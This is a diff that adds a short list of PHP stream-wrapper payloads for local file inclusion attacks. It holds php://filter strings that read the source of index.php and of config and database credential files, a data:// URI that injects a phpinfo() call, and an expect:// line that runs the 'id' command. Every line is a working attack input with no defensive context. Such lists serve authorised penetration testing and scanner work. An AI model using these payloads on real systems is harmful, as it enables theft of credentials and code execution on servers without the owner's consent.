@@ -1,0 +1,6 @@
+# PHP Filter Wrapper Payloads
+php://filter/convert.base64-encode/resource=index.php
+php://filter/read=convert.base64-encode/resource=config.php
+php://filter/convert.base64-encode/resource=../config/database.php
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==
+expect://id
